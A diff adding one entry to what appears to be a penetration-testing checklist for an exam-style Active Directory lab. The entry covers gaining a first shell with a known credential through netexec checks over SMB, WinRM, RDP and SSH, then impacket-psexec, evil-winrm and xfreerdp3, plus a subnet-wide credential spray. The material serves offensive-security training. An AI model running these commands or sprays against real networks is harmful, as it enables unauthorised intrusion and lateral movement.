@@ -21198,6 +21198,108 @@
   ]
  },
  {
+  "id": "v4-ad-foothold",
+  "phase": "AD Set: Initial Foothold",
+  "priority": 1,
+  "kind": "check",
+  "env": "either",
+  "workflow": true,
+  "title": "First shell on this host — pick the door the credential opens",
+  "description": "A credential is not a shell. Four doors on a Windows host - SMB admin, WinRM, RDP, SSH on a Linux member - and the account's groups decide which one opens. Check all four from Kali in ten seconds, walk through the first that says Pwn3d!, read local.txt.",
+  "objective": "Turn the credential you hold into a shell on this host by the least-privileged door its groups allow, and read local.txt before anything else.",
+  "commands": [
+   {
+    "cmd": "nxc smb $IP -u '<USER>' -p '<PASS>' -d '<DOMAIN>'",
+    "explanation": "Step one: [+] alone means a valid domain user with no admin here; [+] with (Pwn3d!) means local admin, and the psexec step below gives SYSTEM"
+   },
+   {
+    "cmd": "nxc winrm $IP -u '<USER>' -p '<PASS>' -d '<DOMAIN>'",
+    "explanation": "Step two: (Pwn3d!) here means the account is in Remote Management Users, so evil-winrm gives a shell in the user's own context even with no SMB admin"
+   },
+   {
+    "cmd": "nxc rdp $IP -u '<USER>' -p '<PASS>' -d '<DOMAIN>'",
+    "explanation": "Step three: (Pwn3d!) means Remote Desktop Users, so xfreerdp3 gives a desktop session - the door for a user with no WinRM"
+   },
+   {
+    "cmd": "nxc ssh $IP -u '<USER>' -p '<PASS>'",
+    "explanation": "Step four, a Linux member or a Windows host with OpenSSH: [+] means the same domain password logs in over SSH"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "impacket-psexec '<DOMAIN>'/'<USER>':'<PASS>'@$IP",
+    "explanation": "SMB said Pwn3d!: a SYSTEM shell straight away, no privilege escalation needed on this host"
+   },
+   {
+    "cmd": "evil-winrm -i $IP -u '<USER>' -p '<PASS>'",
+    "explanation": "WinRM said Pwn3d!: a PowerShell shell as the user, with upload and download built in"
+   },
+   {
+    "cmd": "xfreerdp3 /v:$IP /u:'<USER>' /p:'<PASS>' /d:'<DOMAIN>' /cert:ignore /dynamic-resolution +clipboard",
+    "explanation": "RDP said Pwn3d!: a desktop as the user, with clipboard so the flag and commands move both ways"
+   },
+   {
+    "cmd": "ssh '<USER>'@$IP",
+    "explanation": "SSH said [+]: a shell on the Linux member, or on a Windows host with OpenSSH, as the domain user"
+   },
+   {
+    "cmd": "type C:\\Users\\'<USER>'\\Desktop\\local.txt & whoami & hostname & ipconfig",
+    "explanation": "In the interactive shell on the host: the flag first, then the proof lines the report needs - the flag is read on the host, never from Kali",
+    "note": "local.txt is read in an interactive shell on the host; the three proof lines go in the screenshot with it",
+    "env": "windows"
+   },
+   {
+    "cmd": "nxc smb $SUBNET -u '<USER>' -p '<PASS>' -d '<DOMAIN>' --continue-on-success",
+    "explanation": "No door on this host? The same credential often opens the next one - every [+] on another host is a foothold there"
+   }
+  ],
+  "expected": "nxc prints [+] DOMAIN\\\\user:pass for a valid login and appends (Pwn3d!) on the protocol whose group the account is in; the matching shell step then lands a prompt on the host, and local.txt reads from the user's Desktop.",
+  "interpretation": "Use a credential through the least-privileged path its groups allow: WinRM needs Remote Management Users, RDP needs Remote Desktop Users, psexec needs local admin. Pwn3d! on SMB is admin - take psexec and skip privilege escalation on this host. Pwn3d! on WinRM or RDP only is a user shell - read local.txt, then the state card decides whether you escalate here or go at the domain. [+] with no Pwn3d! anywhere is a valid domain account with no door on this host: that is not a dead end, it is a spray - the same credential is tried on every other host in the set before you touch an exploit here.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "A shell on this host and local.txt read - record it in Evidence and go to the state card: local or domain, user or admin.",
+    "next": "v4-ad-state"
+   },
+   {
+    "set": "done_none",
+    "when": "The credential is valid but no door on this host for this account - COMPLETE here, spray it across the set.",
+    "next": "v3-ad-newcred-loop"
+   },
+   {
+    "set": "review",
+    "when": "The web app or a service on the host is the way in instead of a credential - come back here once it hands you an account; try default credentials first.",
+    "next": "v3-sa-24"
+   },
+   {
+    "set": "blocked",
+    "when": "Something is missing - no credential yet, or a door that answers but drops the session - note what it is and come back when you have it."
+   }
+  ],
+  "seeAlso": [
+   {
+    "id": "v4-ad-state",
+    "title": "Which state am I in?",
+    "why": "the first question once you have the shell"
+   },
+   {
+    "id": "v3-sa-26",
+    "title": "Reverse shells",
+    "why": "when the door is an exploit, not a credential"
+   },
+   {
+    "id": "v3-ad-7",
+    "title": "PsExec / WMI / WinRM",
+    "why": "the same doors on the next host, with hashes too"
+   }
+  ],
+  "tools": [
+   "netexec",
+   "evil-winrm",
+   "impacket-psexec"
+  ]
+ },
+ {
   "id": "v4-ad-state",
   "phase": "AD Set: Windows Post-Exploitation",
   "priority": 1,
